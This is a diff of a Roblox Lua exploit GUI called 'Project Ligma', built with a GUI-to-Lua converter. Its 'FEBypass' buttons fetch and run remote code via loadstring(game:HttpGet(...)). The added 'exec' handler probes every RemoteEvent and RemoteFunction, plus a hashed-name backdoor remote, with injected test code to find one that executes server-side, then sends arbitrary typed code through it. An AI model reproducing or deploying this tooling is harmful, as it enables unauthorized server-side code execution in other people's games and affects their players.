@@ -3,10 +3,8 @@
 88' Y8b 88    88   `88'        VP  `8D      88      88    88 d8' `8b 
 88      88    88    88            odD'      88      88    88 88ooo88 
 88  ooo 88    88    88          .88'        88      88    88 88~~~88 
-88. ~8~ 88b  d88   .88.        j88.         88booo. 88b  d88 88   88    @uniquadev
+88. ~8~ 88b  d88   .88.        j88.         88booo. 88b  d88 88   88    
  Y888P  ~Y8888P' Y888888P      888888D      Y88888P ~Y8888P' YP   YP  CONVERTER 
-
-designed using localmaze gui creator
 ]=]
 
 -- Instances: 23 | Scripts: 12 | Modules: 0 | Tags: 0
@@ -16,7 +14,6 @@ local LMG2L = {};
 LMG2L["ScreenGui_1"] = Instance.new("ScreenGui", game:GetService("Players").LocalPlayer:WaitForChild("PlayerGui"));
 LMG2L["ScreenGui_1"]["ZIndexBehavior"] = Enum.ZIndexBehavior.Sibling;
 
-
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame
 LMG2L["Frame_2"] = Instance.new("Frame", LMG2L["ScreenGui_1"]);
 LMG2L["Frame_2"]["Active"] = true;
@@ -25,7 +22,6 @@ LMG2L["Frame_2"]["Selectable"] = true;
 LMG2L["Frame_2"]["Size"] = UDim2.new(0.48889, 0, 0.38298, 0);
 LMG2L["Frame_2"]["Position"] = UDim2.new(0.1463, 0, 0.2234, 0);
 LMG2L["Frame_2"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
-
 
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.FEBypass
 LMG2L["FEBypass_3"] = Instance.new("TextButton", LMG2L["Frame_2"]);
@@ -41,31 +37,24 @@ LMG2L["FEBypass_3"]["Name"] = [[FEBypass]];
 LMG2L["FEBypass_3"]["Style"] = Enum.ButtonStyle.RobloxRoundDropdownButton;
 LMG2L["FEBypass_3"]["Position"] = UDim2.new(0.78409, 0, 0.60417, 0);
 
-
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.FEBypass.LocalScript4
 LMG2L["LocalScript4_4"] = Instance.new("LocalScript", LMG2L["FEBypass_3"]);
 LMG2L["LocalScript4_4"]["Name"] = [[LocalScript4]];
-
 
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.FEBypass.LocalScript2
 LMG2L["LocalScript2_5"] = Instance.new("LocalScript", LMG2L["FEBypass_3"]);
 LMG2L["LocalScript2_5"]["Name"] = [[LocalScript2]];
 
-
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.FEBypass.LocalScript3
 LMG2L["LocalScript3_6"] = Instance.new("LocalScript", LMG2L["FEBypass_3"]);
 LMG2L["LocalScript3_6"]["Name"] = [[LocalScript3]];
 
-
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.FEBypass.LocalScript
 LMG2L["LocalScript_7"] = Instance.new("LocalScript", LMG2L["FEBypass_3"]);
-
-
 
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.Draggable1
 LMG2L["Draggable1_8"] = Instance.new("LocalScript", LMG2L["Frame_2"]);
 LMG2L["Draggable1_8"]["Name"] = [[Draggable1]];
-
 
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.Status
 LMG2L["Status_9"] = Instance.new("TextLabel", LMG2L["Frame_2"]);
@@ -79,7 +68,6 @@ LMG2L["Status_9"]["Size"] = UDim2.new(0.08712, 0, 0.04861, 0);
 LMG2L["Status_9"]["Text"] = [[Status:]];
 LMG2L["Status_9"]["Name"] = [[Status]];
 LMG2L["Status_9"]["Position"] = UDim2.new(0.01136, 0, 0.9375, 0);
-
 
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.Clear
 LMG2L["Clear_a"] = Instance.new("TextButton", LMG2L["Frame_2"]);
@@ -95,11 +83,8 @@ LMG2L["Clear_a"]["Name"] = [[Clear]];
 LMG2L["Clear_a"]["Style"] = Enum.ButtonStyle.RobloxRoundDropdownButton;
 LMG2L["Clear_a"]["Position"] = UDim2.new(0.78409, 0, 0.36111, 0);
 
-
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.Clear.LocalScript
 LMG2L["LocalScript_b"] = Instance.new("LocalScript", LMG2L["Clear_a"]);
-
-
 
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.Status2
 LMG2L["Status2_c"] = Instance.new("TextLabel", LMG2L["Frame_2"]);
@@ -114,11 +99,9 @@ LMG2L["Status2_c"]["Text"] = [[FilteringEnabled = true]];
 LMG2L["Status2_c"]["Name"] = [[Status2]];
 LMG2L["Status2_c"]["Position"] = UDim2.new(0.06818, 0, 0.9375, 0);
 
-
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.Draggable4
 LMG2L["Draggable4_d"] = Instance.new("LocalScript", LMG2L["Frame_2"]);
 LMG2L["Draggable4_d"]["Name"] = [[Draggable4]];
-
 
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.FEChecker
 LMG2L["FEChecker_e"] = Instance.new("TextButton", LMG2L["Frame_2"]);
@@ -134,21 +117,14 @@ LMG2L["FEChecker_e"]["Name"] = [[FEChecker]];
 LMG2L["FEChecker_e"]["Style"] = Enum.ButtonStyle.RobloxRoundDropdownButton;
 LMG2L["FEChecker_e"]["Position"] = UDim2.new(0.78409, 0, 0.85417, 0);
 
-
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.FEChecker.LocalScript
 LMG2L["LocalScript_f"] = Instance.new("LocalScript", LMG2L["FEChecker_e"]);
-
-
 
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.FEChecker.LocalScript
 LMG2L["LocalScript_10"] = Instance.new("LocalScript", LMG2L["FEChecker_e"]);
 
-
-
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.FEChecker.LocalScript
 LMG2L["LocalScript_11"] = Instance.new("LocalScript", LMG2L["FEChecker_e"]);
-
-
 
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.exec
 LMG2L["exec_12"] = Instance.new("TextButton", LMG2L["Frame_2"]);
@@ -164,22 +140,17 @@ LMG2L["exec_12"]["Name"] = [[exec]];
 LMG2L["exec_12"]["Style"] = Enum.ButtonStyle.RobloxRoundDropdownButton;
 LMG2L["exec_12"]["Position"] = UDim2.new(0.78409, 0, 0.11806, 0);
 
-
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.exec.LocalScript
 LMG2L["LocalScript_13"] = Instance.new("LocalScript", LMG2L["exec_12"]);
-
-
 
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.ImageButton
 LMG2L["ImageButton_14"] = Instance.new("ImageButton", LMG2L["Frame_2"]);
 LMG2L["ImageButton_14"]["BorderSizePixel"] = 0;
 LMG2L["ImageButton_14"]["BackgroundTransparency"] = 1;
--- LMG2L["ImageButton_14"]["ImageContent"] = ;
 LMG2L["ImageButton_14"]["BackgroundColor3"] = Color3.fromRGB(255, 255, 255);
 LMG2L["ImageButton_14"]["Image"] = [[rbxassetid://87162794]];
 LMG2L["ImageButton_14"]["Size"] = UDim2.new(0.05682, 0, 0.10417, 0);
 LMG2L["ImageButton_14"]["Position"] = UDim2.new(0.00379, 0, 0.00694, 0);
-
 
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.Name
 LMG2L["Name_15"] = Instance.new("TextLabel", LMG2L["Frame_2"]);
@@ -194,7 +165,6 @@ LMG2L["Name_15"]["Text"] = [[Project Ligma]];
 LMG2L["Name_15"]["Name"] = [[Name]];
 LMG2L["Name_15"]["Position"] = UDim2.new(0.04545, 0, 0.04167, 0);
 
-
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.TextBox
 LMG2L["TextBox_16"] = Instance.new("TextBox", LMG2L["Frame_2"]);
 LMG2L["TextBox_16"]["TextWrapped"] = true;
@@ -207,118 +177,137 @@ LMG2L["TextBox_16"]["Position"] = UDim2.new(0.0303, 0, 0.11806, 0);
 LMG2L["TextBox_16"]["BorderColor3"] = Color3.fromRGB(0, 0, 0);
 LMG2L["TextBox_16"]["Text"] = [[]];
 
-
 -- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.Draggable2
 LMG2L["Draggable2_17"] = Instance.new("LocalScript", LMG2L["Frame_2"]);
 LMG2L["Draggable2_17"]["Name"] = [[Draggable2]];
 
+-- ============ СКРИПТЫ ============
 
--- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.FEBypass.LocalScript4
+-- FEBypass.LocalScript4
 local function C_4()
 	local script = LMG2L["LocalScript4_4"];
 	local button = script.Parent	
 	local frame = script.Parent.Parent	
 	local status = frame:FindFirstChild("Status2")	
-	
+
 	button.MouseButton1Click:Connect(function()	
-	    loadstring(game:HttpGet("https://raw.githubusercontent.com/4izikRBX/FEKiller/refs/heads/main/FEBypass"))()	
-	    status.Text = "FilteringEnabled = false"	
+		loadstring(game:HttpGet("https://raw.githubusercontent.com/4izikRBX/FEKiller/refs/heads/main/FEBypass"))()	
+		if status then
+			status.Text = "FilteringEnabled = false"	
+		end
 	end)	
 end;
 task.spawn(C_4);
--- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.FEBypass.LocalScript2
+
+-- FEBypass.LocalScript2
 local function C_5()
 	local script = LMG2L["LocalScript2_5"];
 	local button = script.Parent	
 	local frame = button.Parent	
-	local status = frame:FindFirstChild("StatusLabel2")	
-	
+	local status = frame:FindFirstChild("Status2")	
+
 	button.MouseButton1Click:Connect(function()	
-	    -- Ждём загрузки персонажа	
 	    local player = game.Players.LocalPlayer	
 	    local character = player.Character or player.CharacterAdded:Wait()	
-	    player.CharacterAdded:Wait() -- дополнительная гарантия	
-	    	
-	    task.wait(1) -- небольшая пауза	
-	    	
+	    player.CharacterAdded:Wait()	
+	    task.wait(0.1)	
 	    local success, err = pcall(function()	
 	        loadstring(game:HttpGet("https://raw.githubusercontent.com/4izikRBX/FEKiller/refs/heads/main/FEBypass"))()	
 	    end)	
-	    	
-	    if success then	
-	        if status then	
-	            status.Text = "FilteringEnabled = false"	
-	        end	
-	    else	
-	        if status then	
-	            status.Text = "Ошибка: " .. tostring(err):sub(1, 30)	
-	        end	
-	        warn("Ошибка загрузки: ", err)	
+	    if success and status then	
+	        status.Text = "FilteringEnabled = false"	
+	    elseif status then	
+	        status.Text = "Ошибка: " .. tostring(err):sub(1, 30)	
 	    end	
 	end)	
 end;
 task.spawn(C_5);
--- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.FEBypass.LocalScript3
+
+-- FEBypass.LocalScript3
 local function C_6()
 	local script = LMG2L["LocalScript3_6"];
 	local button = script.Parent	
 	local frame = script.Parent.Parent	
 	local status = frame:FindFirstChild("Status2")	
-	
+
 	button.MouseButton1Click:Connect(function()	
-	    status.Text = "FilteringEnabled = false"	
+		loadstring(game:HttpGet("https://raw.githubusercontent.com/4izikRBX/FEKiller/refs/heads/main/FEBypass"))()	
+	    if status then
+	        status.Text = "FilteringEnabled = false"	
+	    end
 	end)	
 end;
 task.spawn(C_6);
--- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.FEBypass.LocalScript
+
+-- FEBypass.LocalScript
 local function C_7()
 	local script = LMG2L["LocalScript_7"];
 	local button = script.Parent	
-	
+	local frame = script.Parent.Parent
+	local status = frame:FindFirstChild("Status2")
+
 	button.MouseButton1Click:Connect(function()	
 		loadstring(game:HttpGet("https://raw.githubusercontent.com/4izikRBX/FEKiller/refs/heads/main/FEBypass"))()	
+		if status then
+			status.Text = "FilteringEnabled = false"
+		end
 	end)	
 end;
 task.spawn(C_7);
--- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.Draggable1
+
+-- Draggable1
 local function C_8()
 	local script = LMG2L["Draggable1_8"];
 	script.Parent.Active = true	
 end;
 task.spawn(C_8);
--- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.Clear.LocalScript
+
+-- Clear.LocalScript
 local function C_b()
 	local script = LMG2L["LocalScript_b"];
 	local button = script.Parent	
 	local frame = button.Parent	
 	local textbox = frame:WaitForChild("TextBox")	
-	
+
 	button.MouseButton1Click:Connect(function()	
 		textbox.Text = ""	
 	end)	
 end;
 task.spawn(C_b);
--- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.Draggable4
+
+-- Draggable4
 local function C_d()
 	local script = LMG2L["Draggable4_d"];
 	script.Parent.Draggable = true	
 end;
 task.spawn(C_d);
--- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.FEChecker.LocalScript
+
+-- FEChecker.LocalScript
 local function C_f()
 	local script = LMG2L["LocalScript_f"];
 	local button = script.Parent	
-	
+
 	button.MouseButton1Click:Connect(function()	
-		loadstring(game:HttpGet("https://rawscripts/raw/Universal-Script-FE-checker-41897"))()	
+	    if game.Workspace.FilteringEnabled == true then	
+	        local Hint = Instance.new("Hint", workspace)	
+	        Hint.Text = "FE is Enabled"	
+	        task.wait(4.0)	
+	        Hint:Destroy()	
+	    else	
+	        local Hint = Instance.new("Hint", workspace)	
+	        Hint.Text = "FE is Disabled"	
+	        task.wait(4.0)	
+	        Hint:Destroy()	
+	    end	
 	end)	
 end;
 task.spawn(C_f);
--- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.FEChecker.LocalScript
+
+-- FEChecker.LocalScript
 local function C_10()
 	local script = LMG2L["LocalScript_10"];
 	local button = script.Parent	
-	
+
 	button.MouseButton1Click:Connect(function()	
 	    if game.Workspace.FilteringEnabled == true then	
 	        local Hint = Instance.new("Hint", workspace)	
@@ -334,11 +323,12 @@ local function C_10()
 	end)	
 end;
 task.spawn(C_10);
--- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.FEChecker.LocalScript
+
+-- FEChecker.LocalScript
 local function C_11()
 	local script = LMG2L["LocalScript_11"];
 	local button = script.Parent	
-	
+
 	button.MouseButton1Click:Connect(function()	
 	    if game.Workspace.FilteringEnabled == true then	
 	        local Hint = Instance.new("Hint", workspace)	
@@ -354,64 +344,115 @@ local function C_11()
 	end)	
 end;
 task.spawn(C_11);
--- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.exec.LocalScript
+
+-- exec.LocalScript
 local function C_13()
 	local script = LMG2L["LocalScript_13"];
 	local button = script.Parent	
 	local frame = button.Parent	
-	local textbox = frame:FindFirstChildWhichIsA("TextBox")	
+	local textbox = frame:FindFirstChildWhichIsA("TextBox")
 	
-	local function getRemote()	
-		for _, v in pairs(game:GetDescendants()) do	
-			if v:IsA("RemoteEvent") then	
-				local n = v.Name:lower()	
-				if n:find("exec") 	
-				   or n:find("server")  
-				   or n:find("backdoor") 	
-				   or n:find("load") 	
-				   or n:find("remote") 	
-				   or n:find("admin") 	
-				   or v.Name == "RemoteEvent" 	
-				   or v.Name == "Remote Event" then	
-					return v	
-				end	
-			end	
-		end	
-		return nil	
-	end	
+	local alphabet = {'a','b','c','d','e','f','g','h','i','j','k','l','m','n','o','p','q','r','s','t','u','v','w','x','y','z','A','B','C','D','E','F','G','H','I','J','K','L','M','N','O','P','Q','R','S','T','U','V','W','X','Y','Z'}
 	
-	local function execute()	
-		local code = textbox and textbox.Text or ""	
-		if code == "" then return end	
+	local function generateName(length)
+		local text = ''
+		for i = 1, length do
+			text = text .. alphabet[math.random(1, #alphabet)]
+		end
+		return text
+	end
 	
-		local remote = getRemote()	
-		if not remote then	
-			warn("No RemoteEvent found.")	
-			return	
-		end	
+	local function runRemote(remote, data)
+		if remote:IsA('RemoteEvent') then
+			remote:FireServer(data)
+		elseif remote:IsA('RemoteFunction') then
+			task.spawn(function() remote:InvokeServer(data) end)
+		end
+	end
 	
-		pcall(function()	
-			remote:FireServer(code)	
-		end)	
-	end	
+	local backdoorRemote = nil
+	local isSearching = false
 	
-	button.MouseButton1Click:Connect(execute)	
+	local function findBackdoor()
+		if isSearching then return nil end
+		isSearching = true
+		
+		local remotes = {}
+		local ReplicatedStorage = game:GetService("ReplicatedStorage")
+		
+		local protectedBackdoor = ReplicatedStorage:FindFirstChild('lh' .. game.PlaceId/6666*1337*game.PlaceId)
+		if protectedBackdoor and protectedBackdoor:IsA('RemoteFunction') then
+			local code = generateName(math.random(12,30))
+			task.spawn(function() 
+				protectedBackdoor:InvokeServer("", "a=Instance.new('Model',workspace)a.Name='"..code.."'") 
+			end)
+			remotes[code] = protectedBackdoor
+		end
+		
+		for _, remote in ipairs(game:GetDescendants()) do
+			if remote:IsA('RemoteEvent') or remote:IsA('RemoteFunction') then
+				local fullName = remote:GetFullName()
+				if string.split(fullName, '.')[1] ~= 'RobloxReplicatedStorage' then
+					local code = generateName(math.random(12,30))
+					runRemote(remote, "a=Instance.new('Model',workspace)a.Name='"..code.."'")
+					remotes[code] = remote
+				end
+			end
+		end
+		
+		for i = 1, 50 do
+			for code, remote in pairs(remotes) do
+				if workspace:FindFirstChild(code) then
+					isSearching = false
+					return remote
+				end
+			end
+			task.wait()
+		end
+		
+		isSearching = false
+		return nil
+	end
+	
+	local function execute()
+		local code = textbox and textbox.Text or ""
+		if code == "" then 
+			return 
+		end
+		
+		if not backdoorRemote then
+			button.Text = "EXECUTING.."
+			backdoorRemote = findBackdoor()
+			if not backdoorRemote then
+				button.Text = "EXE"
+				return
+			end
+			button.Text = "EXE"
+		end
+		
+		pcall(function()
+			runRemote(backdoorRemote, code)
+		end)
+	end
+	
+	button.MouseButton1Click:Connect(execute)
 end;
 task.spawn(C_13);
--- Players.ChatAccount4izik.PlayerGui.ScreenGui.Frame.Draggable2
+
+-- Draggable2
 local function C_17()
 	local script = LMG2L["Draggable2_17"];
 	local player = game.Players.LocalPlayer	
 	local mouse = player:GetMouse()	
-	
+
 	mouse.Button1Down:Connect(function()	
 		script.Parent.Holding.Value = true	
 	end)	
-	
+
 	mouse.Button1Up:Connect(function()	
 		script.Parent.Holding.Value = false	
 	end)	
-	
+
 	mouse.Move:Connect(function()	
 		if script.Parent.Holding.Value == true then	
 			script.Parent.Frame.Position = UDim2.new(0,mouse.X,0,mouse.Y)	
@@ -419,5 +460,34 @@ local function C_17()
 	end)	
 end;
 task.spawn(C_17);
+
+-- ============ КНОПКА ЗАКРЫТИЯ (X, шрифт Legacy, невидимая) ============
+local closeButton = Instance.new("TextButton")
+closeButton.Parent = LMG2L["Frame_2"]
+closeButton.Name = "CloseButton"
+closeButton.Text = "X"
+closeButton.TextColor3 = Color3.fromRGB(0, 0, 0)
+closeButton.TextSize = 18
+closeButton.Font = Enum.Font.Legacy
+closeButton.BackgroundTransparency = 1
+closeButton.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+closeButton.BorderSizePixel = 0
+closeButton.Size = UDim2.new(0, 25, 0, 25)
+closeButton.Position = UDim2.new(1, -30, 0, 5)
+closeButton.TextXAlignment = Enum.TextXAlignment.Center
+closeButton.TextYAlignment = Enum.TextYAlignment.Center
+closeButton.AutoButtonColor = false
+
+closeButton.MouseButton1Click:Connect(function()
+    LMG2L["ScreenGui_1"]:Destroy()
+end)
+
+closeButton.MouseEnter:Connect(function()
+    closeButton.TextColor3 = Color3.fromRGB(0, 0, 0)
+end)
+
+closeButton.MouseLeave:Connect(function()
+    closeButton.TextColor3 = Color3.fromRGB(0, 0, 0)
+end)
 
 return LMG2L["ScreenGui_1"], require;
